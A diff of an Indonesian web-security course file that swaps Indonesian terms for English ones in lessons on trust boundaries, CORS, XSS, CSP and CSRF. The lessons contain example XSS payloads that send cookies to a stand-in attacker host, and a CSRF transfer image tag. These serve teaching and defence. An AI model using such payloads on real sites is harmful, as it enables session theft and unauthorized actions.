@@ -71,12 +71,12 @@ export const lessons: LessonDraft[] = [
         {
           term: 'zero trust',
           meaning:
-            'Sikap yang menolak menjadikan **posisi jaringan** sebagai bukti kewenangan. Permintaan yang datang dari dalam jaringan kantor, dari sesama container, atau dari halaman admin yang tidak ada tautannya tetap harus membuktikan diri. Alasannya sederhana, yaitu satu akun bocor atau satu lubang saja sudah cukup untuk menempatkan penyerang di dalam perimeter.',
+            'Sikap yang menolak menjadikan **posisi jaringan** sebagai bukti kewenangan. Permintaan yang datang dari dalam jaringan kantor, dari sesama container, atau dari halaman admin yang tidak ada link-nya tetap harus membuktikan diri. Alasannya sederhana, yaitu satu akun bocor atau satu lubang saja sudah cukup untuk menempatkan penyerang di dalam perimeter.',
         },
         {
           term: 'DevTools',
           meaning:
-            'Perkakas bawaan browser yang dibuka dengan F12. Di dalamnya ada tab Network yang memperlihatkan setiap permintaan beserta isinya, tab Console yang bisa menjalankan JavaScript apa pun di halaman itu, dan tab Application yang memperlihatkan cookie dan penyimpanan lokal. Semua orang punya perkakas ini, termasuk pengunjung situsmu.',
+            'Perkakas bawaan browser yang dibuka dengan F12. Di dalamnya ada tab Network yang memperlihatkan setiap permintaan beserta isinya, tab Console yang bisa menjalankan JavaScript apa pun di halaman itu, dan tab Application yang memperlihatkan cookie dan local storage. Semua orang punya perkakas ini, termasuk pengunjung situsmu.',
         },
       ),
 
@@ -187,7 +187,7 @@ export const lessons: LessonDraft[] = [
         'Peta trust boundary fitur komentar. Semua baris "Tidak" harus divalidasi ulang di server.',
       ),
       p(
-        'Baris keempat yang paling sering disalahpahami, jadi ia layak dibahas tersendiri. Cookie memang disimpan di browser dan pengunjung bisa melihat serta menghapusnya, tetapi isi cookie sesi biasanya berupa nilai acak panjang atau nilai bertanda tangan. Pengunjung bisa membuangnya, namun tidak bisa mengarang nilai baru yang dianggap sah oleh server, karena ia tidak memegang kunci penandatangannya.',
+        'Baris keempat yang paling sering disalahpahami, jadi ia layak dibahas tersendiri. Cookie memang disimpan di browser dan pengunjung bisa melihat serta menghapusnya, tetapi isi cookie sesi biasanya berupa nilai acak panjang atau nilai bertanda tangan. Pengunjung bisa membuangnya, namun tidak bisa mengarang nilai baru yang dianggap sah oleh server, karena ia tidak memegang signing key-nya.',
       ),
       p(
         'Contoh konkretnya begini. Cookie sesi berisi nilai seperti `sesi=8f2a1c9b4e7d...`, yaitu tiga puluh dua karakter acak yang dihasilkan server dan disimpan di tabel sesi. Pengunjung bisa membukanya di tab Application pada DevTools, menyalinnya, bahkan menghapusnya. Yang tidak bisa ia lakukan adalah mengarang nilai baru yang kebetulan ada di tabel sesi milik orang lain, karena peluang menebaknya praktis nol.',
@@ -324,7 +324,7 @@ export const lessons: LessonDraft[] = [
 
       h2('Studi kasus di project nyata'),
       p(
-        'Batas kepercayaan adalah garis tempat data berhenti berada di bawah kendalimu. Untuk aplikasi fullstack, garis itu tepat berada di antara peramban dan server, dan segalanya di sisi peramban dapat diubah oleh siapa pun yang mau.',
+        'Batas kepercayaan adalah garis tempat data berhenti berada di bawah kendalimu. Untuk aplikasi fullstack, garis itu tepat berada di antara browser dan server, dan segalanya di sisi browser dapat diubah oleh siapa pun yang mau.',
       ),
       p(
         'Pernyataan itu terdengar teoretis sampai diukur. Ambil satu formulir React dengan validasi yang lengkap, lalu panggil endpoint-nya langsung.',
@@ -360,7 +360,7 @@ export const lessons: LessonDraft[] = [
       code(
         'ts',
         `
-        // RENTAN: seluruh badan permintaan disalin ke basis data.
+        // RENTAN: seluruh request body disalin ke basis data.
         await db.pengguna.update({ where: { id }, data: { ...req.body } });
         // Pengguna mengirim {"nama":"Ana","peran":"admin"} -> naik pangkat sendiri.
 
@@ -372,14 +372,14 @@ export const lessons: LessonDraft[] = [
         `,
       ),
       p(
-        'Sisi kedua dari batas ini adalah bahwa seluruh kode yang dikirim ke peramban bisa dibaca, dan itu juga bisa dibuktikan pada project ini sendiri.',
+        'Sisi kedua dari batas ini adalah bahwa seluruh kode yang dikirim ke browser bisa dibaca, dan itu juga bisa dibuktikan pada project ini sendiri.',
       ),
       code(
         'text',
         `
         Diperiksa pada keluaran build produksi project ini:
 
-          jumlah berkas JavaScript klien : 30
+          jumlah file JavaScript klien : 30
           string dari materi kurikulum yang terbaca di dalamnya:
             NEXT_PUBLIC_
 
@@ -482,7 +482,7 @@ export const lessons: LessonDraft[] = [
           [
             'Mempercayai id pengguna yang dikirim klien',
             'Klien kan tahu siapa dirinya',
-            'Id pengguna diambil dari SESI yang diverifikasi server, tidak pernah dari badan permintaan',
+            'Id pengguna diambil dari SESI yang diverifikasi server, tidak pernah dari request body',
           ],
         ],
       ),
@@ -839,7 +839,7 @@ export const lessons: LessonDraft[] = [
 
       h2('Studi kasus di project nyata'),
       p(
-        'Same-origin policy sering dijelaskan sebagai "peramban memblokir permintaan lintas origin", dan rumusan itu keliru dengan cara yang menyesatkan. Yang diblokir bukan permintaannya melainkan **pembacaan jawabannya**, dan selisih itu menentukan cara kerja CORS.',
+        'Same-origin policy sering dijelaskan sebagai "browser memblokir permintaan lintas origin", dan rumusan itu keliru dengan cara yang menyesatkan. Yang diblokir bukan permintaannya melainkan **pembacaan jawabannya**, dan selisih itu menentukan cara kerja CORS.',
       ),
       p(
         'Bagian yang paling sering tidak diketahui adalah bahwa JavaScript hanya boleh membaca sebagian kecil header respons.',
@@ -865,11 +865,11 @@ export const lessons: LessonDraft[] = [
         `,
         {
           caption:
-            'Header-nya tiba di peramban dalam kedua kasus. Yang berbeda adalah apakah JavaScript boleh melihatnya.',
+            'Header-nya tiba di browser dalam kedua kasus. Yang berbeda adalah apakah JavaScript boleh melihatnya.',
         },
       ),
       p(
-        'Inilah sebabnya paginasi berbasis header gagal secara diam-diam pada API lintas origin. Servernya mengirim `X-Total-Count` dengan benar, peramban menerimanya, dan `r.headers.get(...)` mengembalikan `null`.',
+        'Inilah sebabnya paginasi berbasis header gagal secara diam-diam pada API lintas origin. Servernya mengirim `X-Total-Count` dengan benar, browser menerimanya, dan `r.headers.get(...)` mengembalikan `null`.',
       ),
       p('Hal kedua yang perlu dilihat langsung adalah kapan preflight benar-benar terjadi.'),
       code(
@@ -889,7 +889,7 @@ export const lessons: LessonDraft[] = [
         `,
       ),
       p(
-        'Perbedaan itu punya akibat praktis. Permintaan sederhana **sudah sampai dan sudah dijalankan server** sebelum peramban memutuskan boleh atau tidaknya jawabannya dibaca, dan itulah alasan CORS tidak pernah bisa menggantikan otorisasi.',
+        'Perbedaan itu punya akibat praktis. Permintaan sederhana **sudah sampai dan sudah dijalankan server** sebelum browser memutuskan boleh atau tidaknya jawabannya dibaca, dan itulah alasan CORS tidak pernah bisa menggantikan otorisasi.',
       ),
       code(
         'ts',
@@ -920,7 +920,7 @@ export const lessons: LessonDraft[] = [
 
       h2('Saat error-nya muncul'),
       p(
-        'Pesan CORS dari peramban sangat spesifik, dan membacanya sampai akhir hampir selalu langsung menunjukkan apa yang kurang.',
+        'Pesan CORS dari browser sangat spesifik, dan membacanya sampai akhir hampir selalu langsung menunjukkan apa yang kurang.',
       ),
       code(
         'text',
@@ -947,7 +947,7 @@ export const lessons: LessonDraft[] = [
         `,
         {
           caption:
-            'Pesan lengkapnya hanya ada di konsol peramban. Blok catch hanya menerima "Failed to fetch".',
+            'Pesan lengkapnya hanya ada di konsol browser. Blok catch hanya menerima "Failed to fetch".',
         },
       ),
       p(
@@ -974,7 +974,7 @@ export const lessons: LessonDraft[] = [
           permintaan dari app.contoh.id  -> CDN menyimpan jawaban
                                             berisi Allow-Origin: app.contoh.id
           permintaan dari admin.contoh.id -> CDN menyajikan salinan yang
-                                            SAMA, dan peramban menolaknya
+                                            SAMA, dan browser menolaknya
 
         Gejalanya: gagal untuk sebagian pengguna, berhasil untuk yang lain,
         berubah-ubah sesudah beberapa menit. Tidak ada yang berubah di kode.
@@ -990,7 +990,7 @@ export const lessons: LessonDraft[] = [
         [
           [
             'Menganggap CORS mencegah permintaan sampai ke server',
-            'Kan diblokir peramban',
+            'Kan diblokir browser',
             'Diukur, permintaan sederhana SUDAH tiba dan dijalankan. Yang diblokir adalah pembacaan jawabannya',
           ],
           [
@@ -1001,7 +1001,7 @@ export const lessons: LessonDraft[] = [
           [
             'Memakai `*` bersama `credentials: include`',
             'Biar tidak repot mendaftar origin',
-            'Peramban menolaknya, dan bila `*` diganti pantulan, seluruh perlindungannya hilang',
+            'Browser menolaknya, dan bila `*` diganti pantulan, seluruh perlindungannya hilang',
           ],
           [
             'Lupa `Access-Control-Expose-Headers`',
@@ -1016,12 +1016,12 @@ export const lessons: LessonDraft[] = [
           [
             'Mengandalkan CORS sebagai kontrol akses',
             'Yang boleh kan sudah didaftar',
-            'CORS hanya berlaku di peramban. `curl` dan server lain mengabaikannya sepenuhnya',
+            'CORS hanya berlaku di browser. `curl` dan server lain mengabaikannya sepenuhnya',
           ],
         ],
       ),
       p(
-        'Baris terakhir menjelaskan kenapa daftar origin bukan pengganti autentikasi. Aturan CORS ditegakkan oleh peramban atas nama penggunanya, bukan oleh servermu atas nama datamu. Begitu permintaannya datang dari sesuatu yang bukan peramban, seluruh daftar itu tidak berpengaruh sama sekali, dan yang tersisa hanyalah pemeriksaan yang kamu tulis sendiri di sisi server.',
+        'Baris terakhir menjelaskan kenapa daftar origin bukan pengganti autentikasi. Aturan CORS ditegakkan oleh browser atas nama penggunanya, bukan oleh servermu atas nama datamu. Begitu permintaannya datang dari sesuatu yang bukan browser, seluruh daftar itu tidak berpengaruh sama sekali, dan yang tersisa hanyalah pemeriksaan yang kamu tulis sendiri di sisi server.',
       ),
       references(
         {
@@ -1085,12 +1085,12 @@ export const lessons: LessonDraft[] = [
         {
           term: 'reflected XSS',
           meaning:
-            'Payload berada **di dalam URL** lalu dipantulkan kembali ke halaman, misalnya pada halaman hasil pencarian yang menampilkan kata kuncinya. Korban harus mengeklik tautan buatan penyerang lebih dulu, jadi penyebarannya lewat pesan, email, atau iklan.',
+            'Payload berada **di dalam URL** lalu dipantulkan kembali ke halaman, misalnya pada halaman hasil pencarian yang menampilkan kata kuncinya. Korban harus mengeklik link buatan penyerang lebih dulu, jadi penyebarannya lewat pesan, email, atau iklan.',
         },
         {
           term: 'DOM-based XSS',
           meaning:
-            'Payload tidak pernah menyentuh server sama sekali. Semuanya terjadi di browser ketika JavaScript membaca sesuatu dari URL atau penyimpanan lokal, lalu menuliskannya ke halaman. Karena server tidak pernah melihatnya, log server sama sekali bersih dan varian ini paling sulit terdeteksi.',
+            'Payload tidak pernah menyentuh server sama sekali. Semuanya terjadi di browser ketika JavaScript membaca sesuatu dari URL atau local storage, lalu menuliskannya ke halaman. Karena server tidak pernah melihatnya, log server sama sekali bersih dan varian ini paling sulit terdeteksi.',
         },
         {
           term: 'sink',
@@ -1105,7 +1105,7 @@ export const lessons: LessonDraft[] = [
         {
           term: 'sanitization (sanitasi)',
           meaning:
-            'Membuang bagian berbahaya dari HTML sambil mempertahankan bagian yang aman. Berbeda dari escaping, karena hasil sanitasi memang tetap ditampilkan sebagai HTML. Hanya dipakai ketika kamu benar-benar butuh menampilkan HTML dari pengguna, misalnya pada editor teks kaya.',
+            'Membuang bagian berbahaya dari HTML sambil mempertahankan bagian yang aman. Berbeda dari escaping, karena hasil sanitasi memang tetap ditampilkan sebagai HTML. Hanya dipakai ketika kamu benar-benar butuh menampilkan HTML dari pengguna, misalnya pada editor rich text.',
         },
         {
           term: '`textContent` dan `innerHTML`',
@@ -1120,7 +1120,7 @@ export const lessons: LessonDraft[] = [
         {
           term: 'DOMPurify',
           meaning:
-            'Library sanitasi HTML yang paling banyak dipakai. Ia mengurai HTML memakai parser browser lalu membuang tag dan atribut yang tidak ada di daftar amannya. Dipakai karena menulis sanitizer sendiri hampir selalu gagal menutup semua kasus tepi.',
+            'Library sanitasi HTML yang paling banyak dipakai. Ia mengurai HTML memakai parser browser lalu membuang tag dan atribut yang tidak ada di daftar amannya. Dipakai karena menulis sanitizer sendiri hampir selalu gagal menutup semua edge case.',
         },
       ),
 
@@ -1129,7 +1129,7 @@ export const lessons: LessonDraft[] = [
         ['Varian', 'Payload disimpan di', 'Korban terkena saat', 'Terlihat di log server?'],
         [
           ['Stored', 'Database', 'Membuka halaman biasa', 'Ya, saat penyisipan'],
-          ['Reflected', 'URL', 'Mengeklik tautan buatan penyerang', 'Ya, di query string'],
+          ['Reflected', 'URL', 'Mengeklik link buatan penyerang', 'Ya, di query string'],
           [
             'DOM-based',
             'URL atau penyimpanan browser',
@@ -1148,15 +1148,15 @@ export const lessons: LessonDraft[] = [
         const nama = new URLSearchParams(location.search).get('nama');
         document.getElementById('sapaan').innerHTML = 'Halo, ' + nama;
 
-        // Penyerang membagikan tautan ini:
+        // Penyerang membagikan link ini:
         // https://toko.com/sambutan?nama=<img src=x onerror="fetch('https://penyerang.id?c='+document.cookie)">
         `,
       ),
       p(
-        'Dua baris pertama adalah kode yang sangat lazim ditulis, dan keduanya sudah cukup untuk membuka lubang penuh. Nilai `nama` datang dari URL yang sepenuhnya dikendalikan pengirim tautan, lalu mendarat di `innerHTML` yang memang bertugas mengurai teks sebagai HTML. Tidak ada satu baris pun yang salah secara sintaks, dan itulah sebabnya kerentanan ini lolos dari tinjauan biasa.',
+        'Dua baris pertama adalah kode yang sangat lazim ditulis, dan keduanya sudah cukup untuk membuka lubang penuh. Nilai `nama` datang dari URL yang sepenuhnya dikendalikan pengirim link, lalu mendarat di `innerHTML` yang memang bertugas mengurai teks sebagai HTML. Tidak ada satu baris pun yang salah secara sintaks, dan itulah sebabnya kerentanan ini lolos dari tinjauan biasa.',
       ),
       p(
-        'Perhatikan payload-nya memakai `<img src=x onerror=...>` alih-alih `<script>`. Bentuk itu dipilih karena tag `script` yang dimasukkan lewat `innerHTML` memang tidak dijalankan browser, sehingga banyak orang menyimpulkan `innerHTML` sudah aman. Kesimpulan itu keliru, sebab atribut penanganan kejadian seperti `onerror` tetap berjalan. Nilai `src=x` sengaja dibuat menunjuk berkas yang tidak ada supaya `onerror` pasti terpicu.',
+        'Perhatikan payload-nya memakai `<img src=x onerror=...>` alih-alih `<script>`. Bentuk itu dipilih karena tag `script` yang dimasukkan lewat `innerHTML` memang tidak dijalankan browser, sehingga banyak orang menyimpulkan `innerHTML` sudah aman. Kesimpulan itu keliru, sebab atribut penanganan kejadian seperti `onerror` tetap berjalan. Nilai `src=x` sengaja dibuat menunjuk file yang tidak ada supaya `onerror` pasti terpicu.',
       ),
       p(
         'Perbaikannya satu kata, yaitu mengganti `innerHTML` menjadi `textContent`. Sesudah diganti, payload yang sama akan tampil di layar sebagai tulisan `<img src=x onerror=...>` dan tidak ada yang dijalankan. Kalau nama pengunjung memang perlu dicetak tebal, bangun elemennya dengan `createElement` lalu isi teksnya, jangan merangkai HTML sebagai string.',
@@ -1185,7 +1185,7 @@ export const lessons: LessonDraft[] = [
         'Yang dilakukan React di titik itu sebenarnya sederhana, yaitu mengubah lima karakter yang punya arti khusus di HTML menjadi bentuk entitasnya. Tanda `<` menjadi `&lt;`, tanda `>` menjadi `&gt;`, ampersand menjadi `&amp;`, dan kedua jenis tanda kutip menjadi bentuk entitasnya masing-masing. Sesudah diubah, browser tidak punya cara membaca teks itu sebagai awal sebuah tag.',
       ),
       p(
-        'Perlu diketahui juga bahwa React tidak menyimpan hasil escaping itu ke database. Yang tersimpan tetap teks aslinya, dan pengubahan terjadi setiap kali komponen dirender. Bentuk ini disengaja dan lebih baik, sebab data yang sama bisa dipakai di tempat lain yang aturannya berbeda, misalnya dikirim sebagai email teks biasa atau diekspor ke berkas CSV.',
+        'Perlu diketahui juga bahwa React tidak menyimpan hasil escaping itu ke database. Yang tersimpan tetap teks aslinya, dan pengubahan terjadi setiap kali komponen dirender. Bentuk ini disengaja dan lebih baik, sebab data yang sama bisa dipakai di tempat lain yang aturannya berbeda, misalnya dikirim sebagai email teks biasa atau diekspor ke file CSV.',
       ),
       p(
         'Perilaku yang sama berlaku di Blade milik Laravel lewat `{{ $isi }}`, di Vue lewat interpolasi biasa, dan di banyak template engine lain. Karena itu, aplikasi yang ditulis dengan framework modern dan tanpa trik tambahan biasanya sudah bebas XSS pada jalur normalnya. Masalahnya selalu muncul di tempat seseorang sengaja keluar dari jalur itu.',
@@ -1213,13 +1213,13 @@ export const lessons: LessonDraft[] = [
         'Keempatnya punya satu kesamaan, yaitu semuanya adalah cara **meminta** browser membaca nilai sebagai HTML atau kode. Tidak satu pun dari keempatnya bug pada frameworknya. Semuanya bekerja persis seperti yang dijanjikan dokumentasinya, dan justru itulah masalahnya ketika nilai yang diberikan berasal dari luar.',
       ),
       p(
-        'Nomor tiga paling sering terlewat karena tidak terlihat seperti menampilkan HTML. Atribut `href` menerima skema `javascript:`, jadi tautan bernilai `javascript:fetch("https://penyerang.id?c="+document.cookie)` akan menjalankan kode saat diklik. Perbaikannya adalah memeriksa skema tautannya sebelum dipakai.',
+        'Nomor tiga paling sering terlewat karena tidak terlihat seperti menampilkan HTML. Atribut `href` menerima skema `javascript:`, jadi link bernilai `javascript:fetch("https://penyerang.id?c="+document.cookie)` akan menjalankan kode saat diklik. Perbaikannya adalah memeriksa skema link-nya sebelum dipakai.',
       ),
       p(
         'Atribut `src` punya masalah yang mirip meski jalurnya berbeda. Nilai `src` pada tag `img` yang menunjuk alamat penyerang akan memberi tahu penyerang kapan halaman itu dibuka dan dari alamat IP mana, sekaligus mengirimkan header `Referer` yang bisa memuat id di dalam URL halamanmu. Untuk tag `iframe` dan `object`, nilai `src` bahkan bisa memuat halaman utuh milik penyerang di dalam halamanmu.',
       ),
       p(
-        'Berkas SVG layak disebut tersendiri karena ia sering dianggap gambar biasa. SVG sebenarnya adalah dokumen XML yang boleh memuat tag `script`, sehingga berkas SVG yang diunggah pengguna lalu ditampilkan langsung dari origin situsmu bisa menjalankan JavaScript penuh. Ini juga alasan sub-bab 3.3 menyarankan menyajikan unggahan dengan `Content-Disposition: attachment`.',
+        'File SVG layak disebut tersendiri karena ia sering dianggap gambar biasa. SVG sebenarnya adalah dokumen XML yang boleh memuat tag `script`, sehingga file SVG yang diunggah pengguna lalu ditampilkan langsung dari origin situsmu bisa menjalankan JavaScript penuh. Ini juga alasan sub-bab 3.3 menyarankan menyajikan unggahan dengan `Content-Disposition: attachment`.',
       ),
       code(
         'ts',
@@ -1241,12 +1241,12 @@ export const lessons: LessonDraft[] = [
         'Fungsi ini memakai `new URL` alih-alih memeriksa teksnya dengan pencocokan pola. Bedanya penting, karena parser URL bawaan browser sudah menangani seluruh bentuk aneh yang biasa dipakai untuk menyamarkan skema, misalnya huruf besar kecil bercampur, spasi di depan, atau karakter kendali di tengah kata `javascript`.',
       ),
       p(
-        'Argumen kedua `https://situsku.com` adalah alamat dasar, yang membuat tautan relatif seperti `/produk/7` tetap sah dan tidak ikut ditolak. Blok `catch` menangani nilai yang bahkan bukan URL, dan keduanya berakhir mengembalikan `#` sehingga tautannya menjadi tidak berbahaya alih-alih membuat halaman gagal dirender.',
+        'Argumen kedua `https://situsku.com` adalah alamat dasar, yang membuat link relatif seperti `/produk/7` tetap sah dan tidak ikut ditolak. Blok `catch` menangani nilai yang bahkan bukan URL, dan keduanya berakhir mengembalikan `#` sehingga link-nya menjadi tidak berbahaya alih-alih membuat halaman gagal dirender.',
       ),
 
       h2('Kalau HTML memang harus ditampilkan'),
       p(
-        'Ada kasus sah tempat pengguna memang perlu mengirim HTML, misalnya editor teks kaya pada aplikasi blog. Untuk kasus itu, jawabannya adalah sanitasi, dan sanitasi harus dilakukan **di server** meski editornya berada di browser.',
+        'Ada kasus sah tempat pengguna memang perlu mengirim HTML, misalnya editor rich text pada aplikasi blog. Untuk kasus itu, jawabannya adalah sanitasi, dan sanitasi harus dilakukan **di server** meski editornya berada di browser.',
       ),
       code(
         'ts',
@@ -1357,7 +1357,7 @@ export const lessons: LessonDraft[] = [
 
       h2('Studi kasus di project nyata'),
       p(
-        'XSS adalah satu-satunya kerentanan dalam daftar ini yang dijalankan **di peramban pengguna lain**, memakai sesi dan izin orang itu. Karena itu akibatnya tidak dibatasi oleh apa pun yang dilakukan servermu sesudah kodenya berjalan.',
+        'XSS adalah satu-satunya kerentanan dalam daftar ini yang dijalankan **di browser pengguna lain**, memakai sesi dan izin orang itu. Karena itu akibatnya tidak dibatasi oleh apa pun yang dilakukan servermu sesudah kodenya berjalan.',
       ),
       p(
         'Perbedaan antara jalur yang aman dan yang berbahaya bisa dilihat langsung dengan isi yang sama persis.',
@@ -1395,17 +1395,17 @@ export const lessons: LessonDraft[] = [
           [
             'Reflected',
             'Dari URL, dipantulkan kembali ke halaman, misalnya kata pencarian',
-            'Hanya yang mengklik tautan buatan penyerang',
+            'Hanya yang mengklik link buatan penyerang',
           ],
           [
             'DOM-based',
             'Dari `location.hash`, `location.search`, atau `postMessage`, diolah JavaScript',
-            'Yang mengklik tautan, dan **servernya tidak pernah melihat muatannya**',
+            'Yang mengklik link, dan **servernya tidak pernah melihat muatannya**',
           ],
         ],
       ),
       p(
-        'Baris terakhir penting untuk cara bertahan. Pada DOM-based, bagian setelah tanda pagar **tidak pernah dikirim ke server**, jadi validasi sisi server, WAF, dan log akses tidak akan pernah melihatnya. Satu-satunya yang bisa menutupnya adalah kode di peramban itu sendiri.',
+        'Baris terakhir penting untuk cara bertahan. Pada DOM-based, bagian setelah tanda pagar **tidak pernah dikirim ke server**, jadi validasi sisi server, WAF, dan log akses tidak akan pernah melihatnya. Satu-satunya yang bisa menutupnya adalah kode di browser itu sendiri.',
       ),
       code(
         'ts',
@@ -1416,7 +1416,7 @@ export const lessons: LessonDraft[] = [
         // Yang membatalkannya persis satu API, dan namanya memang peringatan.
         <p dangerouslySetInnerHTML={{ __html: komentar.isi }} />   // BAHAYA
 
-        // Bila HTML memang dibutuhkan (editor teks kaya), bersihkan
+        // Bila HTML memang dibutuhkan (editor rich text), bersihkan
         // dengan pustaka sanitasi yang dirawat, di SISI SERVER, dan
         // simpan hasil bersihnya — bukan membersihkan saat merender.
 
@@ -1437,7 +1437,7 @@ export const lessons: LessonDraft[] = [
       code(
         'text',
         `
-        Di konsol peramban, ketika CSP menghentikannya:
+        Di konsol browser, ketika CSP menghentikannya:
 
           Refused to execute inline script because it violates the
           following Content Security Policy directive: "script-src 'self'"
@@ -1480,7 +1480,7 @@ export const lessons: LessonDraft[] = [
         `,
       ),
       p(
-        'Lapisan keempat perlu dibaca dengan jujur. `HttpOnly` mencegah pencurian cookie, dan **tidak** mencegah penyalahgunaannya. Skrip yang berjalan di halamanmu tetap bisa memanggil endpoint apa pun atas nama pengguna, sebab peramban akan menyertakan cookie itu secara otomatis. Yang dibeli `HttpOnly` adalah pencegahan agar sesinya tidak bisa dibawa keluar dan dipakai di tempat lain.',
+        'Lapisan keempat perlu dibaca dengan jujur. `HttpOnly` mencegah pencurian cookie, dan **tidak** mencegah penyalahgunaannya. Skrip yang berjalan di halamanmu tetap bisa memanggil endpoint apa pun atas nama pengguna, sebab browser akan menyertakan cookie itu secara otomatis. Yang dibeli `HttpOnly` adalah pencegahan agar sesinya tidak bisa dibawa keluar dan dipakai di tempat lain.',
       ),
 
       h2('Kesalahan umum pemula'),
@@ -1639,7 +1639,7 @@ export const lessons: LessonDraft[] = [
         "Baris `object-src 'none'` menutup tag `<object>` dan `<embed>`, yang merupakan sisa era Flash dan hampir tidak pernah dipakai lagi. Keduanya tetap layak ditutup karena keduanya bisa memuat konten yang dieksekusi, dan biaya menutupnya nol untuk aplikasi modern.",
       ),
       p(
-        'Baris `base-uri \'self\'` menutup serangan yang jarang dibicarakan. Tag `<base>` yang disisipkan penyerang bisa mengubah alamat dasar seluruh tautan relatif di halaman, sehingga skrip yang kamu muat dengan `src="/app.js"` justru diambil dari server penyerang. Tanpa directive ini, nonce yang ketat pun bisa dilewati.',
+        'Baris `base-uri \'self\'` menutup serangan yang jarang dibicarakan. Tag `<base>` yang disisipkan penyerang bisa mengubah alamat dasar seluruh link relatif di halaman, sehingga skrip yang kamu muat dengan `src="/app.js"` justru diambil dari server penyerang. Tanpa directive ini, nonce yang ketat pun bisa dilewati.',
       ),
       p(
         'Nilai `data:` pada `img-src` mengizinkan gambar yang ditulis langsung di HTML dalam bentuk teks terkodekan. Nilai ini aman untuk gambar, tetapi **tidak boleh** dipasang pada `script-src`, karena di sana ia sama artinya dengan mengizinkan penyerang menuliskan skrip apa pun langsung di dalam atribut.',
@@ -1744,7 +1744,7 @@ export const lessons: LessonDraft[] = [
         'Baris `headers.set("x-nonce", nonce)` menitipkan nilai tadi ke permintaan supaya komponen server bisa membacanya dan memasangnya di atribut `nonce` tag skrip. Tanpa langkah ini, kebijakannya akan menolak skrip aplikasimu sendiri, dan halamannya berhenti bekerja.',
       ),
       p(
-        'Nilai `strict-dynamic` ditambahkan supaya skrip yang sudah dipercaya boleh memuat berkas lain yang dibutuhkannya. Framework modern memuat potongan JavaScript-nya secara bertahap, dan tanpa nilai ini kamu harus mendaftar setiap alamat berkasnya, yang mustahil dijaga tetap benar.',
+        'Nilai `strict-dynamic` ditambahkan supaya skrip yang sudah dipercaya boleh memuat file lain yang dibutuhkannya. Framework modern memuat potongan JavaScript-nya secara bertahap, dan tanpa nilai ini kamu harus mendaftar setiap alamat file-nya, yang mustahil dijaga tetap benar.',
       ),
 
       h2('Menerapkannya tanpa merusak situs'),
@@ -1767,7 +1767,7 @@ export const lessons: LessonDraft[] = [
         },
       ),
       p(
-        'Langkah ketiga adalah yang menentukan hasil akhirnya. Godaan terbesar saat menerapkan CSP adalah menambahkan `unsafe-inline` begitu ada satu pelanggaran yang sulit diperbaiki, dan satu keputusan itu mengembalikan seluruh kebijakan ke titik nol. Kalau sebuah library benar-benar menuntutnya, gantilah library-nya atau muat lewat berkas terpisah.',
+        'Langkah ketiga adalah yang menentukan hasil akhirnya. Godaan terbesar saat menerapkan CSP adalah menambahkan `unsafe-inline` begitu ada satu pelanggaran yang sulit diperbaiki, dan satu keputusan itu mengembalikan seluruh kebijakan ke titik nol. Kalau sebuah library benar-benar menuntutnya, gantilah library-nya atau muat lewat file terpisah.',
       ),
       code(
         'json',
@@ -1844,7 +1844,7 @@ export const lessons: LessonDraft[] = [
         `,
       ),
       p(
-        'Kalimat tentang hash pada pesan pertama penting dibaca. Hash **tidak berlaku** untuk atribut `style`, penangan peristiwa seperti `onclick`, dan navigasi `javascript:`, kecuali `unsafe-hashes` ikut dipasang. Itulah sebabnya memindahkan gaya dan penangan peristiwa ke berkas terpisah hampir selalu lebih murah daripada mencari cara mengizinkannya.',
+        'Kalimat tentang hash pada pesan pertama penting dibaca. Hash **tidak berlaku** untuk atribut `style`, event handler seperti `onclick`, dan navigasi `javascript:`, kecuali `unsafe-hashes` ikut dipasang. Itulah sebabnya memindahkan gaya dan event handler ke file terpisah hampir selalu lebih murah daripada mencari cara mengizinkannya.',
       ),
       code(
         'ts',
@@ -1878,12 +1878,12 @@ export const lessons: LessonDraft[] = [
         },
       ),
       p(
-        'Tiga arahan di akhir sering dilewatkan padahal murah. `object-src` menutup plugin lama, `base-uri` mencegah penyerang mengubah alamat dasar seluruh tautan relatif, dan `form-action` mencegah formulirmu dikirim ke server orang lain.',
+        'Tiga arahan di akhir sering dilewatkan padahal murah. `object-src` menutup plugin lama, `base-uri` mencegah penyerang mengubah alamat dasar seluruh link relatif, dan `form-action` mencegah formulirmu dikirim ke server orang lain.',
       ),
 
       h2('Saat error-nya muncul'),
       p(
-        'Kegagalan CSP punya ciri khas yang membuatnya membingungkan, yaitu **tidak ada satu pun error di sisi server**. Halamannya rusak, log server bersih, dan satu-satunya petunjuk ada di konsol peramban pengguna.',
+        'Kegagalan CSP punya ciri khas yang membuatnya membingungkan, yaitu **tidak ada satu pun error di sisi server**. Halamannya rusak, log server bersih, dan satu-satunya petunjuk ada di konsol browser pengguna.',
       ),
       code(
         'text',
@@ -1936,7 +1936,7 @@ export const lessons: LessonDraft[] = [
         `,
       ),
       p(
-        'Satu jebakan lagi khas Next.js dan kerangka kerja sejenis, yaitu nonce yang tidak pernah cocok karena halamannya di-cache.',
+        'Satu jebakan lagi khas Next.js dan framework sejenis, yaitu nonce yang tidak pernah cocok karena halamannya di-cache.',
       ),
       code(
         'text',
@@ -1977,7 +1977,7 @@ export const lessons: LessonDraft[] = [
           ],
           [
             'Lupa bahwa `style-src` ikut memblokir atribut `style`',
-            'Yang dibatasi kan berkas CSS',
+            'Yang dibatasi kan file CSS',
             'Diukur, latar yang ditulis di atribut `style` menjadi transparan sepenuhnya',
           ],
           [
@@ -1988,7 +1988,7 @@ export const lessons: LessonDraft[] = [
           [
             'Menulis CSP tanpa `object-src`, `base-uri`, `form-action`',
             'Yang penting `script-src`',
-            'Ketiganya menutup pengambilalihan tautan relatif, pengiriman formulir ke server lain, dan plugin lama',
+            'Ketiganya menutup pengambilalihan link relatif, pengiriman formulir ke server lain, dan plugin lama',
           ],
         ],
       ),
@@ -2104,7 +2104,7 @@ export const lessons: LessonDraft[] = [
         'Varian yang bahkan lebih ringkas terjadi bila endpoint yang mengubah data menerima metode `GET`. Untuk itu penyerang tidak butuh form maupun JavaScript, cukup satu baris `<img src="https://bank.com/transfer?tujuan=penyerang&jumlah=5000000">`. Gambar itu tidak akan tampil karena responsnya bukan gambar, dan kegagalan menampilkannya sama sekali tidak menghalangi permintaannya terkirim.',
       ),
       p(
-        'Bentuk itu juga menjelaskan kenapa aturan "aksi yang mengubah data tidak boleh lewat `GET`" berdiri di daftar pertahanan CSRF. Selain karena tag gambar, tautan `GET` ikut tersimpan di riwayat browser, ikut di-cache, dan bisa dipicu ulang oleh crawler yang membuka setiap tautan di sebuah halaman.',
